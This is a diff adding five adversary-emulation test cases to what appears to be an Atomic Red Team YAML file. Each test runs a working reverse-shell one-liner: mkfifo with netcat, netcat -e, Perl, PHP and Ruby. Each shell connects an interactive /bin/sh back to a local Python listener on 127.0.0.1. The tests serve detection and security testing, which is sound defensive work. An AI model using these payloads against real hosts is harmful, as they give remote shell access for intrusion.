@@ -297,3 +297,150 @@ atomic_tests:
     command: sudo emacs -Q -nw --eval '(term "/bin/sh &")'
     name: sh
     elevation_required: true
+- name: Reverse shell via named pipe and netcat
+  description: |
+    Creates a named pipe in /tmp with mkfifo and connects an interactive shell to a netcat connection through it (classic mkfifo reverse shell).
+    A local listener on 127.0.0.1 sends 'id' and 'exit'.
+
+    Upon successful execution: The local listener prints the output of `id` that it received from the reverse shell.
+
+    References:
+    - https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/
+  supported_platforms:
+  - linux
+  input_arguments:
+    port:
+      description: Local port for the reverse shell listener
+      type: integer
+      default: 4440
+  dependency_executor_name: sh
+  dependencies:
+  - description: nc must be installed
+    prereq_command: |
+      if [ -x "$(command -v nc)" ]; then exit 0; else exit 1; fi
+    get_prereq_command: |
+      (which apt-get && apt-get update -q && DEBIAN_FRONTEND=noninteractive apt-get install -y -q netcat-openbsd) || (which dnf && dnf install -y netcat-openbsd) || (which yum && yum install -y netcat-openbsd)
+  executor:
+    command: |
+      python3 -c 'import socket,time;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("127.0.0.1",#{port}));s.listen(1);s.settimeout(20);c,_=s.accept();time.sleep(1);c.sendall(b"id\nexit\n");time.sleep(2);print(c.recv(65536).decode(errors="replace"))' &
+      sleep 1
+      rm -f /tmp/T1059.004_f; mkfifo /tmp/T1059.004_f
+      cat /tmp/T1059.004_f | /bin/sh -i 2>&1 | timeout 15 nc 127.0.0.1 #{port} > /tmp/T1059.004_f
+      wait
+    cleanup_command: |
+      rm -f /tmp/T1059.004_f
+    name: sh
+    elevation_required: false
+- name: Netcat reverse shell with -e
+  description: |
+    Uses the -e option of traditional netcat to bind a shell to an outgoing connection. A local listener on 127.0.0.1 sends 'id' and 'exit'.
+
+    Upon successful execution: The local listener prints the output of `id` that it received from the reverse shell.
+
+    References:
+    - https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/
+  supported_platforms:
+  - linux
+  input_arguments:
+    port:
+      description: Local port for the reverse shell listener
+      type: integer
+      default: 4441
+  dependency_executor_name: sh
+  dependencies:
+  - description: nc.traditional must be installed
+    prereq_command: |
+      if [ -x "$(command -v nc.traditional)" ]; then exit 0; else exit 1; fi
+    get_prereq_command: |
+      (which apt-get && apt-get update -q && DEBIAN_FRONTEND=noninteractive apt-get install -y -q netcat-traditional) || (which dnf && dnf install -y netcat-traditional) || (which yum && yum install -y netcat-traditional)
+  executor:
+    command: |
+      python3 -c 'import socket,time;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("127.0.0.1",#{port}));s.listen(1);s.settimeout(20);c,_=s.accept();time.sleep(1);c.sendall(b"id\nexit\n");time.sleep(2);print(c.recv(65536).decode(errors="replace"))' &
+      sleep 1
+      timeout 15 nc.traditional -e /bin/sh 127.0.0.1 #{port}
+      wait
+    name: sh
+    elevation_required: false
+- name: Perl reverse shell
+  description: |
+    Perl one-liner reverse shell. A local listener on 127.0.0.1 sends 'id' and 'exit'.
+
+    Upon successful execution: The local listener prints the output of `id` that it received from the reverse shell.
+
+    References:
+    - https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/
+  supported_platforms:
+  - linux
+  input_arguments:
+    port:
+      description: Local port for the reverse shell listener
+      type: integer
+      default: 4442
+  executor:
+    command: |
+      python3 -c 'import socket,time;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("127.0.0.1",#{port}));s.listen(1);s.settimeout(20);c,_=s.accept();time.sleep(1);c.sendall(b"id\nexit\n");time.sleep(2);print(c.recv(65536).decode(errors="replace"))' &
+      sleep 1
+      timeout 15 perl -e 'use Socket;$i="127.0.0.1";$p=#{port};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'
+      wait
+    name: sh
+    elevation_required: false
+- name: PHP reverse shell
+  description: |
+    PHP one-liner reverse shell using fsockopen. A local listener on 127.0.0.1 sends 'id' and 'exit'.
+
+    Upon successful execution: The local listener prints the output of `id` that it received from the reverse shell.
+
+    References:
+    - https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/
+  supported_platforms:
+  - linux
+  input_arguments:
+    port:
+      description: Local port for the reverse shell listener
+      type: integer
+      default: 4443
+  dependency_executor_name: sh
+  dependencies:
+  - description: php must be installed
+    prereq_command: |
+      if [ -x "$(command -v php)" ]; then exit 0; else exit 1; fi
+    get_prereq_command: |
+      (which apt-get && apt-get update -q && DEBIAN_FRONTEND=noninteractive apt-get install -y -q php-cli) || (which dnf && dnf install -y php-cli) || (which yum && yum install -y php-cli)
+  executor:
+    command: |
+      python3 -c 'import socket,time;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("127.0.0.1",#{port}));s.listen(1);s.settimeout(20);c,_=s.accept();time.sleep(1);c.sendall(b"id\nexit\n");time.sleep(2);print(c.recv(65536).decode(errors="replace"))' &
+      sleep 1
+      timeout 15 php -r '$sock=fsockopen("127.0.0.1",#{port});exec("/bin/sh -i <&3 >&3 2>&3");'
+      wait
+    name: sh
+    elevation_required: false
+- name: Ruby reverse shell
+  description: |
+    Ruby one-liner reverse shell using TCPSocket. A local listener on 127.0.0.1 sends 'id' and 'exit'.
+
+    Upon successful execution: The local listener prints the output of `id` that it received from the reverse shell.
+
+    References:
+    - https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/
+  supported_platforms:
+  - linux
+  input_arguments:
+    port:
+      description: Local port for the reverse shell listener
+      type: integer
+      default: 4444
+  dependency_executor_name: sh
+  dependencies:
+  - description: ruby must be installed
+    prereq_command: |
+      if [ -x "$(command -v ruby)" ]; then exit 0; else exit 1; fi
+    get_prereq_command: |
+      (which apt-get && apt-get update -q && DEBIAN_FRONTEND=noninteractive apt-get install -y -q ruby) || (which dnf && dnf install -y ruby) || (which yum && yum install -y ruby)
+  executor:
+    command: |
+      python3 -c 'import socket,time;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("127.0.0.1",#{port}));s.listen(1);s.settimeout(20);c,_=s.accept();time.sleep(1);c.sendall(b"id\nexit\n");time.sleep(2);print(c.recv(65536).decode(errors="replace"))' &
+      sleep 1
+      timeout 15 ruby -rsocket -e 'c=TCPSocket.new("127.0.0.1",#{port}); exec(*%w( sh -i ), in: c, out: c, err: c)'
+      wait
+    name: sh
+    elevation_required: false
